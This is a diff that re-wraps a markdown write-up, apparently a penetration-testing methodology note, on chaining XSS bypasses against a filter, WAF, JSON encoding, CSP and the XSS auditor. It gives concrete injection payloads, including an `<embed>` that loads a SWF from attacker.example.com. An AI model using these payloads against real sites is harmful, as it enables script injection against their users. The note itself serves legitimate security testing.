@@ -2,19 +2,27 @@
 
 ## Overview
 
-User input reflected inside `<script>` block — multiple independent defences (XSS filter, WAF, JSON encoding, CSP, browser XSS auditor) each defeated individually and chained. Key techniques: semicolon-prefix filter bypass, null-byte WAF evasion, throwaway-attribute JSON encoding breakout, `<embed>`-based CSP bypass using Flash SWF w/ `allowscriptaccess='always'`, null-byte/tab-character XSS auditor confusion.
+User input reflected inside `<script>` block — multiple independent defences
+(XSS filter, WAF, JSON encoding, CSP, browser XSS auditor) each defeated
+individually and chained. Key techniques: semicolon-prefix filter bypass,
+null-byte WAF evasion, throwaway-attribute JSON encoding breakout,
+`<embed>`-based CSP bypass using Flash SWF w/ `allowscriptaccess='always'`,
+null-byte/tab-character XSS auditor confusion.
 
 ## Indicators of Vulnerability
 
-- User input reflected inside `<script>` block in JSON structure (e.g., `var data = {"key": "USER_INPUT"}`)
+- User input reflected inside `<script>` block in JSON structure (e.g., `var
+  data = {"key": "USER_INPUT"}`)
 - App XSS filter strips HTML tags but bypassed by prepending `;`
 - WAF blocks common XSS patterns but doesn't normalize null bytes
 - CSP permits `https:` or broad wildcard for `object-src`/`script-src`
-- Same input processing shared across multiple endpoints — JSON encoding flaw systemic
+- Same input processing shared across multiple endpoints — JSON encoding flaw
+  systemic
 
 ## Exploitation Methodology
 
-1. **Locate reflection inside `<script>` block.** Submit canary, inspect for `{"key":"CANARY"}`.
+1. **Locate reflection inside `<script>` block.** Submit canary, inspect for
+   `{"key":"CANARY"}`.
 
 2. **Bypass XSS filter with semicolon prefix.**
 
@@ -23,14 +31,17 @@ User input reflected inside `<script>` block — multiple independent defences (
    # With:    ;</script><u>test passes intact
    ```
 
-3. **Bypass WAF with null-byte insertion.** `%00` within blocked tokens — WAF sees modified string; app strips null bytes; browser sees clean HTML.
+3. **Bypass WAF with null-byte insertion.** `%00` within blocked tokens — WAF
+   sees modified string; app strips null bytes; browser sees clean HTML.
 
    ```
    # <sc%00ript> → WAF sees "sc\x00ript"; app strips; browser sees <script>
    # alert/**/(1) — comment obfuscates function-call pattern
    ```
 
-4. **Break JSON encoding with throwaway attribute.** JSON encoding converts first `=` → `:`, breaking attr syntax. Sacrificial first attribute absorbs transformation.
+4. **Break JSON encoding with throwaway attribute.** JSON encoding converts
+   first `=` → `:`, breaking attr syntax. Sacrificial first attribute absorbs
+   transformation.
 
    ```
    # Without throwaway: embed/sr%00c='...' → embed/sr%00c:'...' (broken)
@@ -38,7 +49,9 @@ User input reflected inside `<script>` block — multiple independent defences (
    ;</script><embed/test='asdf'/sr%00c='//attacker.example.com/xss.swf'>
    ```
 
-5. **Bypass CSP via `<embed>` with Flash SWF.** If `object-src` permits `https:`, load external SWF w/ `allowscriptaccess='always'`. SWF calls back via `ExternalInterface`:
+5. **Bypass CSP via `<embed>` with Flash SWF.** If `object-src` permits
+   `https:`, load external SWF w/ `allowscriptaccess='always'`. SWF calls back
+   via `ExternalInterface`:
 
    ```actionscript
    ExternalInterface.call("0);}catch(e){};alert(document.domain);//");
@@ -79,7 +92,8 @@ Content-Security-Policy: script-src 'self' https:; object-src https:
 
 ## Validation
 
-**CONFIRM** — Submit `;</script><u>CANARY</u>`. If `<u>CANARY</u>` renders in DOM, breakout confirmed.
+**CONFIRM** — Submit `;</script><u>CANARY</u>`. If `<u>CANARY</u>` renders in
+DOM, breakout confirmed.
 
 **EXPLOIT** — Chain full sequence; confirm `alert(document.domain)` fires.
 
@@ -103,8 +117,13 @@ Severity: **P2** (stored) / **P3** (reflected).
 
 ## Key Takeaways
 
-- Semicolon prefix (`;`) bypasses XSS filters matching tag patterns at start of injected string.
-- Null-byte (`%00`): WAF sees non-matching string; app strips; browser sees clean HTML.
-- Throwaway-attribute: absorbs JSON `=`→`:` artefact with sacrificial attribute — broadly reusable.
-- Flash `ExternalInterface`-based CSP bypass largely obsolete (Flash EOL); underlying principle — JSONP/`<object>` as alternatives — remains current.
-- JSON encoding flaw in one endpoint almost always systemic — audit all siblings.
+- Semicolon prefix (`;`) bypasses XSS filters matching tag patterns at start of
+  injected string.
+- Null-byte (`%00`): WAF sees non-matching string; app strips; browser sees
+  clean HTML.
+- Throwaway-attribute: absorbs JSON `=`→`:` artefact with sacrificial attribute
+  — broadly reusable.
+- Flash `ExternalInterface`-based CSP bypass largely obsolete (Flash EOL);
+  underlying principle — JSONP/`<object>` as alternatives — remains current.
+- JSON encoding flaw in one endpoint almost always systemic — audit all
+  siblings.
